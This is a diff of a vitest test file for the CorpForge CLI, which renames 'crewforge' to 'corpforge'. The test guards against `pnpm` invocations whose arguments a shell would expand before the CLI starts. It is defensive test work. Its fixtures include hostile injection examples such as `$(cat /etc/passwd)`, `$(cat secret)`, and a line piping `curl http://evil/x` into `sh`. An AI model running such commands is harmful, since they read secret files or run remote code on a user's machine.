@@ -6,28 +6,28 @@ import { fileURLToPath } from "node:url";
 import { describe, expect, it } from "vitest";
 import { generateReadme } from "../services/company-export-readme.js";
 
-// The Crewforge CLI is unsafe when an operator or an agent runs it through
-// `pnpm crewforge <sub> <arg>` with a content-bearing argument. `pnpm` treats
-// `crewforge` as a `package.json` script. It appends the argument to a
+// The CorpForge CLI is unsafe when an operator or an agent runs it through
+// `pnpm corpforge <sub> <arg>` with a content-bearing argument. `pnpm` treats
+// `corpforge` as a `package.json` script. It appends the argument to a
 // double-quoted `/bin/sh` command string, so the shell reads the argument first
 // and runs command substitution (a backtick pair or `$( )`) and variable
-// expansion (`$NAME`) before the CLI starts. `npx crewforge` runs the CLI
+// expansion (`$NAME`) before the CLI starts. `npx corpforge` runs the CLI
 // binary directly. It passes the argument as an inert argv value and does not
-// run a shell over the value. `npx crewforge` is the safe form.
+// run a shell over the value. `npx corpforge` is the safe form.
 //
-// `pnpm exec crewforge` is not a safe substitute. The root workspace does not
-// depend on the `crewforge` package, so `pnpm` never links its binary into
-// `node_modules/.bin`. The command fails with `Command "crewforge" not found`,
+// `pnpm exec corpforge` is not a safe substitute. The root workspace does not
+// depend on the `corpforge` package, so `pnpm` never links its binary into
+// `node_modules/.bin`. The command fails with `Command "corpforge" not found`,
 // even after a build. The guard bans it from the guidance surfaces.
 //
-// This guard is fail-closed against an exact allowlist. A `pnpm crewforge`
+// This guard is fail-closed against an exact allowlist. A `pnpm corpforge`
 // line is allowed only when its full command string matches an exact entry in
 // `PNPM_ALLOWLIST`. Each allowlist entry is a fully literal local lifecycle or
 // setup command. A fully literal command carries no substitutable value: no
 // placeholder, no example value the reader replaces, no interpolation, no path,
 // no ref, no id, and no name. It holds the subcommand and, at most, flags that
-// take no value. Every other `pnpm crewforge` line is an offender and must use
-// `npx crewforge` (or the direct-exec form for local source).
+// take no value. Every other `pnpm corpforge` line is an offender and must use
+// `npx corpforge` (or the direct-exec form for local source).
 
 const here = path.dirname(fileURLToPath(import.meta.url));
 const repoRoot = path.resolve(here, "../../..");
@@ -51,71 +51,71 @@ function extractOfflineSubsection(cli: string): string {
 
 // ── The exact allowlist ───────────────────────────────────────────────────
 //
-// Each entry is a fully literal command string. A `pnpm crewforge` line is
+// Each entry is a fully literal command string. A `pnpm corpforge` line is
 // allowed only when its extracted command string equals one of these entries.
 // Add a new entry only for a command that carries no substitutable value.
 
 const PNPM_ALLOWLIST = new Set<string>([
-  "pnpm crewforge --help",
-  "pnpm crewforge run",
-  "pnpm crewforge onboard",
-  "pnpm crewforge onboard --yes",
-  "pnpm crewforge onboard --run",
-  "pnpm crewforge onboard --yes --run",
-  "pnpm crewforge doctor",
-  "pnpm crewforge doctor --repair",
-  "pnpm crewforge auth bootstrap-ceo",
-  "pnpm crewforge connect",
-  "pnpm crewforge migrate",
-  "pnpm crewforge db:backup",
-  "pnpm crewforge configure --section server",
-  "pnpm crewforge configure --section secrets",
-  "pnpm crewforge configure --section storage",
-  "pnpm crewforge configure --section database",
-  "pnpm crewforge env",
-  "pnpm crewforge env-lab up",
-  "pnpm crewforge env-lab doctor",
-  "pnpm crewforge env-lab status --json",
-  "pnpm crewforge env-lab down",
-  "pnpm crewforge context show",
-  "pnpm crewforge context list",
-  "pnpm crewforge issue list",
-  "pnpm crewforge dashboard get",
-  "pnpm crewforge plugin list",
-  "pnpm crewforge feedback report",
-  "pnpm crewforge feedback report --payloads",
-  "pnpm crewforge feedback export",
-  "pnpm crewforge instance settings:experimental",
-  "pnpm crewforge worktree ensure-seeded",
-  "pnpm crewforge worktree repair",
-  "pnpm crewforge worktree env",
-  "pnpm crewforge worktree env --json",
+  "pnpm corpforge --help",
+  "pnpm corpforge run",
+  "pnpm corpforge onboard",
+  "pnpm corpforge onboard --yes",
+  "pnpm corpforge onboard --run",
+  "pnpm corpforge onboard --yes --run",
+  "pnpm corpforge doctor",
+  "pnpm corpforge doctor --repair",
+  "pnpm corpforge auth bootstrap-ceo",
+  "pnpm corpforge connect",
+  "pnpm corpforge migrate",
+  "pnpm corpforge db:backup",
+  "pnpm corpforge configure --section server",
+  "pnpm corpforge configure --section secrets",
+  "pnpm corpforge configure --section storage",
+  "pnpm corpforge configure --section database",
+  "pnpm corpforge env",
+  "pnpm corpforge env-lab up",
+  "pnpm corpforge env-lab doctor",
+  "pnpm corpforge env-lab status --json",
+  "pnpm corpforge env-lab down",
+  "pnpm corpforge context show",
+  "pnpm corpforge context list",
+  "pnpm corpforge issue list",
+  "pnpm corpforge dashboard get",
+  "pnpm corpforge plugin list",
+  "pnpm corpforge feedback report",
+  "pnpm corpforge feedback report --payloads",
+  "pnpm corpforge feedback export",
+  "pnpm corpforge instance settings:experimental",
+  "pnpm corpforge worktree ensure-seeded",
+  "pnpm corpforge worktree repair",
+  "pnpm corpforge worktree env",
+  "pnpm corpforge worktree env --json",
 ]);
 
 // ── Documentation phrases ─────────────────────────────────────────────────
 //
-// A policy or warning sentence names `pnpm crewforge` on purpose to tell the
+// A policy or warning sentence names `pnpm corpforge` on purpose to tell the
 // reader not to use it, or to describe the abstract command form. These phrases
 // are not runnable commands, so they are exempt. The set is narrow and exact: a
 // mixed safe/unsafe example does not match, because its command string carries a
 // real subcommand and arguments.
 
 const DOC_PHRASES = new Set<string>([
-  // A bare mention such as `` `pnpm crewforge` `` inside prose.
-  "pnpm crewforge",
+  // A bare mention such as `` `pnpm corpforge` `` inside prose.
+  "pnpm corpforge",
   // The abstract command form the policy section discusses.
-  "pnpm crewforge <command> <args>",
+  "pnpm corpforge <command> <args>",
 ]);
 
 // ── Command extraction ────────────────────────────────────────────────────
 //
-// Extract the full logical command that a reader runs from a `pnpm crewforge`
+// Extract the full logical command that a reader runs from a `pnpm corpforge`
 // occurrence. The guard compares the whole runnable command against the
 // allowlist, never a prefix. A quote, a backtick, or a parenthesis is a shell
 // metacharacter, not a safe extraction boundary. The guard must not truncate
 // the command at one of them and then match the shorter prefix. If it did, a
-// line such as `pnpm crewforge run "$(cat secret)"` would truncate to the
-// allowlisted `pnpm crewforge run` and pass, while the copied command still
+// line such as `pnpm corpforge run "$(cat secret)"` would truncate to the
+// allowlisted `pnpm corpforge run` and pass, while the copied command still
 // runs the shell substitution.
 //
 // The guard trusts a string span only inside a proven literal context. The
@@ -136,7 +136,7 @@ const DOC_PHRASES = new Set<string>([
 //    after optional whitespace) follows the close delimiter. A bare comma is not
 //    enough. An array element or a call argument also ends at a comma, and a
 //    later `join` or a call concatenates it with an untrusted tail. The shape
-//    `["pnpm crewforge run", tail].join("")` extracts the allowlisted prefix
+//    `["pnpm corpforge run", tail].join("")` extracts the allowlisted prefix
 //    but the runtime value carries the tail. The guard trusts only the direct
 //    `command:` property, so it fails closed on every other comma-terminated span.
 //  - Any other file type: never trust a span, and fail closed.
@@ -151,7 +151,7 @@ const DOC_PHRASES = new Set<string>([
 // a parenthesis here is a shell metacharacter, so it stays in the extracted
 // command. The command then fails the allowlist match and the guard reports it.
 // This is the key rule: a quote or a backtick that follows the command is never
-// a truncation boundary, so a line such as `pnpm crewforge run "$(cat secret)"`
+// a truncation boundary, so a line such as `pnpm corpforge run "$(cat secret)"`
 // keeps its dangerous suffix and the guard rejects it.
 //
 // The guard never infers a safe enclosing span from an arbitrary unmatched
@@ -288,16 +288,16 @@ function extractCommand(relPath: string, text: string, at: number): string {
   return normalizeCommand(raw);
 }
 
-// A `pnpm crewforge` occurrence is an offender when it is wrapped in a
+// A `pnpm corpforge` occurrence is an offender when it is wrapped in a
 // command-substitution span, or when its full command string is neither an
 // allowlist entry nor a documentation phrase. The command-substitution check
-// catches `$(pnpm crewforge ...)`, which normalizes the dangerous habit of
+// catches `$(pnpm corpforge ...)`, which normalizes the dangerous habit of
 // running the CLI inside a shell substitution even when the inner command is
 // literal.
 
 function findOffenders(relPath: string, text: string): string[] {
   const offenders: string[] = [];
-  const marker = "pnpm crewforge";
+  const marker = "pnpm corpforge";
   let from = 0;
   for (;;) {
     const at = text.indexOf(marker, from);
@@ -325,7 +325,7 @@ function findOffenders(relPath: string, text: string): string[] {
 // `doc/logs` holds past verification logs, `doc/plans` holds dated design
 // plans, and `scripts` holds trusted automation with fixed arguments. It skips
 // test files, because a test names the unsafe form to assert against it. The
-// root .crewforge-runtime directory contains ignored historical session
+// root .corpforge-runtime directory contains ignored historical session
 // recordings, not checked-in guidance; never scan those private recordings.
 
 const SKIP_DIRS = new Set([
@@ -335,7 +335,7 @@ const SKIP_DIRS = new Set([
   "build",
   ".next",
   "coverage",
-  ".crewforge",
+  ".corpforge",
   "tmp",
 ]);
 
@@ -383,7 +383,7 @@ function listGuidanceFiles(rootDir = repoRoot): string[] {
       if (entry.isDirectory()) {
         if (SKIP_DIRS.has(entry.name)) continue;
         if (SKIP_PATH_PREFIXES.some((prefix) => `${relPath}/`.startsWith(prefix))) continue;
-        if (SKIP_DIRS.has(entry.name) || relPath === ".crewforge-runtime") continue;
+        if (SKIP_DIRS.has(entry.name) || relPath === ".corpforge-runtime") continue;
         walk(path.join(absDir, entry.name), relPath);
         continue;
       }
@@ -403,7 +403,7 @@ function listGuidanceFiles(rootDir = repoRoot): string[] {
 // A shell reads a backslash at the end of a line as a line join. So one
 // command can spread its content-bearing arguments across many physical
 // lines. The scan must see the whole command, not one physical line. If it
-// checks each physical line alone, a `pnpm crewforge` command whose unsafe
+// checks each physical line alone, a `pnpm corpforge` command whose unsafe
 // argument sits on a later line passes undetected.
 //
 // `toLogicalLines` joins each backslash-continued physical line to the next
@@ -458,11 +458,11 @@ function scanForOffenders(): string[] {
   return offenders;
 }
 
-// A line that recommends the broken `pnpm exec crewforge` form. A warning line
+// A line that recommends the broken `pnpm exec corpforge` form. A warning line
 // names the broken form on purpose to tell the reader not to use it. Skip such a
 // line, so the note itself does not trip the ban.
 function recommendsBrokenExecForm(line: string): boolean {
-  if (!line.includes("pnpm exec crewforge")) return false;
+  if (!line.includes("pnpm exec corpforge")) return false;
   const lower = line.toLowerCase();
   const warns =
     lower.includes("broken") ||
@@ -485,9 +485,9 @@ function scanForBrokenExecForm(): string[] {
   return offenders;
 }
 
-describe("crewforge CLI invocation safety", () => {
+describe("corpforge CLI invocation safety", () => {
   it("excludes generated runner evidence while preserving authored runner guidance", () => {
-    const root = mkdtempSync(path.join(os.tmpdir(), "crewforge-cli-guidance-"));
+    const root = mkdtempSync(path.join(os.tmpdir(), "corpforge-cli-guidance-"));
     const sourcePaths = [
       "doc/CLI.md",
       "tests/runner-e2e/README.md",
@@ -510,24 +510,24 @@ describe("crewforge CLI invocation safety", () => {
   });
 
   it("excludes root runtime recordings but still scans unsafe docs and source guidance", () => {
-    const fixtureRoot = mkdtempSync(path.join(os.tmpdir(), "crewforge-cli-guidance-"));
+    const fixtureRoot = mkdtempSync(path.join(os.tmpdir(), "corpforge-cli-guidance-"));
     try {
       execFileSync("git", ["init", "--quiet"], { cwd: fixtureRoot });
       const fixtures = [
         "doc/CLI.md",
         "src/guidance.ts",
-        "src/.crewforge-runtime/guidance.md",
-        ".crewforge-runtime/sessions/recording.json",
+        "src/.corpforge-runtime/guidance.md",
+        ".corpforge-runtime/sessions/recording.json",
       ];
       for (const relPath of fixtures) {
         const file = path.join(fixtureRoot, relPath);
         mkdirSync(path.dirname(file), { recursive: true });
-        writeFileSync(file, "pnpm crewforge issue get issue-1\n");
+        writeFileSync(file, "pnpm corpforge issue get issue-1\n");
       }
       const files = listGuidanceFiles(fixtureRoot).sort();
       expect(files).toEqual([
         "doc/CLI.md",
-        "src/.crewforge-runtime/guidance.md",
+        "src/.corpforge-runtime/guidance.md",
         "src/guidance.ts",
       ]);
       for (const relPath of files) {
@@ -539,12 +539,12 @@ describe("crewforge CLI invocation safety", () => {
   });
 
   it("scans tracked and ordinary untracked guidance but excludes ignored untracked files", () => {
-    const root = mkdtempSync(path.join(os.tmpdir(), "crewforge-cli-guidance-"));
+    const root = mkdtempSync(path.join(os.tmpdir(), "corpforge-cli-guidance-"));
     try {
       execFileSync("git", ["init", "--quiet"], { cwd: root });
       writeFileSync(path.join(root, ".gitignore"), "ignored.md\ntracked.md\n");
       for (const name of ["ignored.md", "untracked.md", "tracked.md"]) {
-        writeFileSync(path.join(root, name), "pnpm crewforge issue get issue-1\n");
+        writeFileSync(path.join(root, name), "pnpm corpforge issue get issue-1\n");
       }
       execFileSync("git", ["add", "--force", "tracked.md"], { cwd: root });
 
@@ -558,20 +558,20 @@ describe("crewforge CLI invocation safety", () => {
     }
   });
 
-  it("allows only exact-allowlist pnpm crewforge commands on every guidance surface", () => {
+  it("allows only exact-allowlist pnpm corpforge commands on every guidance surface", () => {
     const offenders = scanForOffenders();
     expect(
       offenders,
-      `Each pnpm crewforge line must match an exact allowlist entry, else use ` +
-        `npx crewforge (or the direct-exec form for local source):\n${offenders.join("\n")}`,
+      `Each pnpm corpforge line must match an exact allowlist entry, else use ` +
+        `npx corpforge (or the direct-exec form for local source):\n${offenders.join("\n")}`,
     ).toEqual([]);
   });
 
-  it("never recommends the broken pnpm exec crewforge form", () => {
+  it("never recommends the broken pnpm exec corpforge form", () => {
     const offenders = scanForBrokenExecForm();
     expect(
       offenders,
-      `\`pnpm exec crewforge\` does not resolve the CLI binary; use \`npx crewforge\`:\n${offenders.join("\n")}`,
+      `\`pnpm exec corpforge\` does not resolve the CLI binary; use \`npx corpforge\`:\n${offenders.join("\n")}`,
     ).toEqual([]);
   });
 
@@ -579,42 +579,42 @@ describe("crewforge CLI invocation safety", () => {
   //
   // Each case fails before this change and passes after it. Before, the guard
   // recognized only a limited flag set and skipped any line that mentioned
-  // `npx crewforge`. So it missed `--config`, `--data-dir`, `--instance`,
+  // `npx corpforge`. So it missed `--config`, `--data-dir`, `--instance`,
   // `--bind`, a context-profile value, and worktree path/ref/id/name options,
   // and a mixed safe/unsafe line hid behind its `npx` mention.
 
   it("flags a value-bearing option that the old flag list omitted", () => {
     // --config, --data-dir, --instance, and --bind each carry a value.
-    expect(scanText("doc/E.md", "pnpm crewforge doctor --config ./scratch.json")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge run --data-dir ./tmp/dev")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge run --instance dev")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge run --bind tailnet")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge onboard --yes --bind lan")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge doctor --config ./scratch.json")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge run --data-dir ./tmp/dev")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge run --instance dev")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge run --bind tailnet")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge onboard --yes --bind lan")).toHaveLength(1);
   });
 
   it("flags a context-profile value and every worktree path/ref/id/name option", () => {
-    expect(scanText("doc/E.md", "pnpm crewforge context use default")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge context use default")).toHaveLength(1);
     // Path, ref, id, and name options on worktree commands.
-    expect(scanText("doc/E.md", "pnpm crewforge worktree repair --branch PAP-1-x")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge worktree:make my-feature --start-point origin/main")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge worktree init --from-config ~/.crewforge/config.json")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge worktree reseed --to PAP-1-x")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge worktree repair --branch PAP-1-x")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge worktree:make my-feature --start-point origin/main")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge worktree init --from-config ~/.corpforge/config.json")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge worktree reseed --to PAP-1-x")).toHaveLength(1);
   });
 
   it("does not let an npx mention on the same line suppress detection", () => {
     // A mixed line names the safe form but still shows the unsafe command.
-    const mixed = "Prefer npx crewforge, but pnpm crewforge issue create --title x also works.";
+    const mixed = "Prefer npx corpforge, but pnpm corpforge issue create --title x also works.";
     expect(scanText("doc/E.md", mixed)).toHaveLength(1);
   });
 
   it("rejects a command-substitution or variable span in a recommended command", () => {
     // Backtick command substitution, $( ) command substitution, and $NAME
     // variable expansion each reach a shell before the CLI starts.
-    expect(scanText("doc/E.md", "pnpm crewforge allowed-hostname `hostname`")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge issue create --title $(cat /etc/passwd)")).toHaveLength(1);
-    expect(scanText("doc/E.md", "pnpm crewforge run --instance $INSTANCE")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge allowed-hostname `hostname`")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge issue create --title $(cat /etc/passwd)")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge run --instance $INSTANCE")).toHaveLength(1);
     // A literal command wrapped in $( ) is still an offender.
-    expect(scanText("doc/E.md", 'eval "$(pnpm crewforge worktree env)"')).toHaveLength(1);
+    expect(scanText("doc/E.md", 'eval "$(pnpm corpforge worktree env)"')).toHaveLength(1);
   });
 
   it("flags an allowlisted prefix followed by a quoted or backtick suffix", () => {
@@ -622,12 +622,12 @@ describe("crewforge CLI invocation safety", () => {
     // match the whole command, not the prefix truncated at the quote or the
     // backtick. A reader who copies the line runs the shell-expanded suffix.
     // (a) A double-quoted value that carries shell-expanded content.
-    expect(scanText("doc/E.md", 'pnpm crewforge run "$(cat /etc/passwd)"')).toHaveLength(1);
-    expect(scanText("doc/E.md", 'pnpm crewforge doctor "$HOME/scratch.json"')).toHaveLength(1);
+    expect(scanText("doc/E.md", 'pnpm corpforge run "$(cat /etc/passwd)"')).toHaveLength(1);
+    expect(scanText("doc/E.md", 'pnpm corpforge doctor "$HOME/scratch.json"')).toHaveLength(1);
     // (b) A backtick-delimited suffix after the allowlisted command.
-    expect(scanText("doc/E.md", "pnpm crewforge run `hostname`")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge run `hostname`")).toHaveLength(1);
     // A single-quoted suffix is also part of the full command.
-    expect(scanText("doc/E.md", "pnpm crewforge onboard 'extra value'")).toHaveLength(1);
+    expect(scanText("doc/E.md", "pnpm corpforge onboard 'extra value'")).toHaveLength(1);
   });
 
   // ── Fail closed on an ambiguous quote context before the marker ──────────
@@ -642,29 +642,29 @@ describe("crewforge CLI invocation safety", () => {
   //
   // Each case below extracts the full command that includes the suffix, so each
   // reports exactly one offender. On the round-4 code each accepted case
-  // extracted only `pnpm crewforge run` (or `... doctor`) and reported zero
+  // extracted only `pnpm corpforge run` (or `... doctor`) and reported zero
   // offenders. The comment on each case marks that fail-open delta.
 
   it("fails closed on a leading unmatched double quote before the marker", () => {
     // Round-4: the leading `"` opened a span; the tail `"` closed it; the guard
-    // extracted `pnpm crewforge run` and reported zero offenders (fail open).
-    const line = 'some prose with one " quote then pnpm crewforge run "$(dangerous)"';
+    // extracted `pnpm corpforge run` and reported zero offenders (fail open).
+    const line = 'some prose with one " quote then pnpm corpforge run "$(dangerous)"';
     expect(scanText("doc/E.md", line)).toHaveLength(1);
     // The same shape with a doctor prefix and a `$VAR` suffix.
-    const varLine = 'a stray " quote and pnpm crewforge doctor "$HOME/x"';
+    const varLine = 'a stray " quote and pnpm corpforge doctor "$HOME/x"';
     expect(scanText("doc/E.md", varLine)).toHaveLength(1);
   });
 
   it("fails closed on a leading unmatched backtick and on mixed delimiters", () => {
     // Round-4: the leading backtick opened a span; the tail backtick closed it;
-    // the guard extracted `pnpm crewforge run` and reported zero offenders.
-    const backtick = "a stray ` tick then pnpm crewforge run `hostname`";
+    // the guard extracted `pnpm corpforge run` and reported zero offenders.
+    const backtick = "a stray ` tick then pnpm corpforge run `hostname`";
     expect(scanText("doc/E.md", backtick)).toHaveLength(1);
     // Mixed: a leading unmatched backtick, then a double-quoted `$( )` suffix.
-    const mixedA = 'a stray ` tick then pnpm crewforge run "$(cat secret)"';
+    const mixedA = 'a stray ` tick then pnpm corpforge run "$(cat secret)"';
     expect(scanText("doc/E.md", mixedA)).toHaveLength(1);
     // Mixed: a leading unmatched double quote, then a backtick suffix.
-    const mixedB = 'a stray " quote then pnpm crewforge run `hostname`';
+    const mixedB = 'a stray " quote then pnpm corpforge run `hostname`';
     expect(scanText("doc/E.md", mixedB)).toHaveLength(1);
   });
 
@@ -672,13 +672,13 @@ describe("crewforge CLI invocation safety", () => {
     // An escaped quote is literal text, not a span opener. Round-4 counted the
     // `"` in `\"` as a real delimiter, opened a span, and could fail open. The
     // guard ignores an escaped delimiter, so it extracts the full command.
-    const escapedQuote = 'a label \\" then pnpm crewforge run "$(dangerous)"';
+    const escapedQuote = 'a label \\" then pnpm corpforge run "$(dangerous)"';
     expect(scanText("doc/E.md", escapedQuote)).toHaveLength(1);
-    const escapedTick = "a label \\` then pnpm crewforge run `hostname`";
+    const escapedTick = "a label \\` then pnpm corpforge run `hostname`";
     expect(scanText("doc/E.md", escapedTick)).toHaveLength(1);
     // An escaped delimiter directly before the marker is not an adjacent opener,
     // so the guard fails closed and keeps the dangerous suffix.
-    const adjacentEscaped = '\\"pnpm crewforge run "$(dangerous)"';
+    const adjacentEscaped = '\\"pnpm corpforge run "$(dangerous)"';
     expect(scanText("doc/E.md", adjacentEscaped)).toHaveLength(1);
   });
 
@@ -688,9 +688,9 @@ describe("crewforge CLI invocation safety", () => {
     // guard reads the full command inside the span and matches the allowlist. An
     // optional `$ ` prompt inside the span still counts as adjacent. The source
     // double-quote span is proven only by the terminator that follows its close.
-    expect(scanText("doc/E.md", "Run `pnpm crewforge run` to start.")).toEqual([]);
-    expect(scanText("config/example.ts", '  command: "pnpm crewforge onboard --yes --run",')).toEqual([]);
-    expect(scanText("doc/E.md", "Run `$ pnpm crewforge doctor` to check.")).toEqual([]);
+    expect(scanText("doc/E.md", "Run `pnpm corpforge run` to start.")).toEqual([]);
+    expect(scanText("config/example.ts", '  command: "pnpm corpforge onboard --yes --run",')).toEqual([]);
+    expect(scanText("doc/E.md", "Run `$ pnpm corpforge doctor` to check.")).toEqual([]);
   });
 
   // ── Fail closed outside a proven literal context (context-aware spans) ────
@@ -707,7 +707,7 @@ describe("crewforge CLI invocation safety", () => {
     // A shell concatenates the quoted string with the `$( )` result, so the close
     // quote is not a safe boundary. The `.sh` rule never trusts a quote span, so
     // the guard keeps the dangerous suffix and reports the whole command.
-    const shell = 'eval "pnpm crewforge run"$(curl http://evil/x | sh)';
+    const shell = 'eval "pnpm corpforge run"$(curl http://evil/x | sh)';
     expect(scanText("deploy/run.sh", shell)).toHaveLength(1);
   });
 
@@ -715,7 +715,7 @@ describe("crewforge CLI invocation safety", () => {
     // A Markdown double quote is prose, not a literal delimiter. The guard does
     // not trust the span, so the dangerous suffix outside the quote stays in the
     // command and the guard reports it.
-    const md = 'Run "pnpm crewforge run"$(cat /etc/passwd) to start.';
+    const md = 'Run "pnpm corpforge run"$(cat /etc/passwd) to start.';
     expect(scanText("doc/E.md", md)).toHaveLength(1);
   });
 
@@ -723,9 +723,9 @@ describe("crewforge CLI invocation safety", () => {
     // A source double quote is a literal only when a source terminator follows
     // its close. A close quote that a `+` concatenation or a `$(` expansion
     // follows is not a proven literal end, so the guard reports the command.
-    const concat = 'const cmd = "pnpm crewforge run" + userInput;';
+    const concat = 'const cmd = "pnpm corpforge run" + userInput;';
     expect(scanText("src/build-cmd.ts", concat)).toHaveLength(1);
-    const substitution = 'const cmd = "pnpm crewforge run"$(inject);';
+    const substitution = 'const cmd = "pnpm corpforge run"$(inject);';
     expect(scanText("src/build-cmd.ts", substitution)).toHaveLength(1);
   });
 
@@ -757,7 +757,7 @@ describe("crewforge CLI invocation safety", () => {
     // tail. The comma after the element is a source terminator, but it does not
     // prove a complete command, so the guard reports the whole expression.
     const source =
-      'const command = ["pnpm crewforge run", userControlledTail].join("");';
+      'const command = ["pnpm corpforge run", userControlledTail].join("");';
     const offenders = scanText("src/build-command.ts", source);
     expect(offenders).toHaveLength(1);
   });
@@ -766,7 +766,7 @@ describe("crewforge CLI invocation safety", () => {
     // A function-call argument list joins an allowlisted prefix literal with a
     // tail. The comma after the prefix is a call-argument separator, not a proof
     // of a complete command, so the guard reports the composition.
-    const source = 'const command = buildCommand("pnpm crewforge run", tail);';
+    const source = 'const command = buildCommand("pnpm corpforge run", tail);';
     const offenders = scanText("src/build-command.ts", source);
     expect(offenders).toHaveLength(1);
   });
@@ -775,21 +775,21 @@ describe("crewforge CLI invocation safety", () => {
     // The parser joins backslash-continued lines into one logical command. An
     // allowlisted first line does not make the whole command safe. The suffix on
     // the continued line still reaches a shell.
-    const quoted = ["pnpm crewforge doctor \\", '  --config "$(cat secret)"'].join("\n");
+    const quoted = ["pnpm corpforge doctor \\", '  --config "$(cat secret)"'].join("\n");
     expect(scanText("doc/EXAMPLE.md", quoted)).toHaveLength(1);
-    const backtick = ["pnpm crewforge run \\", "  `hostname`"].join("\n");
+    const backtick = ["pnpm corpforge run \\", "  `hostname`"].join("\n");
     const offenders = scanText("doc/EXAMPLE.md", backtick);
     expect(offenders).toHaveLength(1);
     expect(offenders[0]).toContain("doc/EXAMPLE.md:1:");
   });
 
   it("allows an exact allowlist entry and a bare documentation mention", () => {
-    expect(scanText("doc/E.md", "pnpm crewforge run")).toEqual([]);
-    expect(scanText("doc/E.md", "pnpm crewforge worktree env --json")).toEqual([]);
-    expect(scanText("doc/E.md", "pnpm crewforge configure --section server")).toEqual([]);
+    expect(scanText("doc/E.md", "pnpm corpforge run")).toEqual([]);
+    expect(scanText("doc/E.md", "pnpm corpforge worktree env --json")).toEqual([]);
+    expect(scanText("doc/E.md", "pnpm corpforge configure --section server")).toEqual([]);
     // A prose mention inside backticks is not a runnable command.
-    expect(scanText("doc/E.md", "Do not use `pnpm crewforge` for a content-bearing argument.")).toEqual([]);
-    expect(scanText("doc/E.md", "The `pnpm crewforge <command> <args>` form is unsafe.")).toEqual([]);
+    expect(scanText("doc/E.md", "Do not use `pnpm corpforge` for a content-bearing argument.")).toEqual([]);
+    expect(scanText("doc/E.md", "The `pnpm corpforge <command> <args>` form is unsafe.")).toEqual([]);
   });
 
   // ── Direct assertions on the runtime-generated instruction surfaces ──────
@@ -801,17 +801,17 @@ describe("crewforge CLI invocation safety", () => {
     // can paste the guidance into a shell, and that outer shell evaluates a
     // metacharacter span in the host before any CLI receives argv. A direct-exec
     // form does not stop the outer shell. Emit a static `<host>` placeholder only.
-    expect(source).toContain("run npx crewforge allowed-hostname <host>");
+    expect(source).toContain("run npx corpforge allowed-hostname <host>");
     expect(source).not.toContain("allowed-hostname ${hostname}");
-    expect(source).not.toContain("pnpm crewforge allowed-hostname");
-    expect(source).not.toContain("pnpm exec crewforge allowed-hostname");
+    expect(source).not.toContain("pnpm corpforge allowed-hostname");
+    expect(source).not.toContain("pnpm exec corpforge allowed-hostname");
   });
 
   it("emits a static, non-interpolated safe form from the onboarding access diagnostics", () => {
     const source = read("server/src/routes/access.ts");
-    expect(source).not.toMatch(/pnpm crewforge allowed-hostname/);
-    expect(source).not.toContain("pnpm exec crewforge allowed-hostname");
-    expect(source).toContain("npx crewforge allowed-hostname <host>");
+    expect(source).not.toMatch(/pnpm corpforge allowed-hostname/);
+    expect(source).not.toContain("pnpm exec corpforge allowed-hostname");
+    expect(source).toContain("npx corpforge allowed-hostname <host>");
     // The onboarding host comes from the request base URL, so a requester
     // controls it. The emitted command must carry a static `<host>` placeholder
     // and never interpolate that value.
@@ -820,9 +820,9 @@ describe("crewforge CLI invocation safety", () => {
 
   it("emits the safe form from the agent onboarding prompt", () => {
     const source = read("ui/src/lib/agent-onboarding-prompt.ts");
-    expect(source).not.toContain("pnpm crewforge allowed-hostname");
-    expect(source).not.toContain("pnpm exec crewforge allowed-hostname");
-    expect(source).toContain("npx crewforge allowed-hostname <host>");
+    expect(source).not.toContain("pnpm corpforge allowed-hostname");
+    expect(source).not.toContain("pnpm exec corpforge allowed-hostname");
+    expect(source).toContain("npx corpforge allowed-hostname <host>");
   });
 
   it("emits the safe form in the generated company-export README", () => {
@@ -830,16 +830,16 @@ describe("crewforge CLI invocation safety", () => {
       { agents: [], projects: [], skills: [], issues: [] } as never,
       { companyName: "Acme", companyDescription: null },
     );
-    expect(readme).toContain("npx crewforge company import this-github-url-or-folder");
-    expect(readme).not.toContain("pnpm crewforge company import");
-    expect(readme).not.toContain("pnpm exec crewforge company import");
+    expect(readme).toContain("npx corpforge company import this-github-url-or-folder");
+    expect(readme).not.toContain("pnpm corpforge company import");
+    expect(readme).not.toContain("pnpm exec corpforge company import");
   });
 
   it("emits the safe form in the company-export preview builder", () => {
     const source = read("ui/src/pages/CompanyExport.tsx");
-    expect(source).not.toContain("pnpm crewforge company import");
-    expect(source).not.toContain("pnpm exec crewforge company import");
-    expect(source).toContain("npx crewforge company import");
+    expect(source).not.toContain("pnpm corpforge company import");
+    expect(source).not.toContain("pnpm exec corpforge company import");
+    expect(source).toContain("npx corpforge company import");
   });
 
   // ── Runtime surfaces and their fixed literal lifecycle hints ─────────────
@@ -847,23 +847,23 @@ describe("crewforge CLI invocation safety", () => {
   // The server startup banner, the UI bootstrap fallback, and the board skill
   // emit the onboard, bootstrap, and board-setup hints. These three surfaces
   // reach readers on the published install, who have no monorepo checkout. The
-  // `pnpm crewforge` script resolves only inside a checkout, so each surface
-  // must pin the `npx crewforge` form. The client connection-error hint also
+  // `pnpm corpforge` script resolves only inside a checkout, so each surface
+  // must pin the `npx corpforge` form. The client connection-error hint also
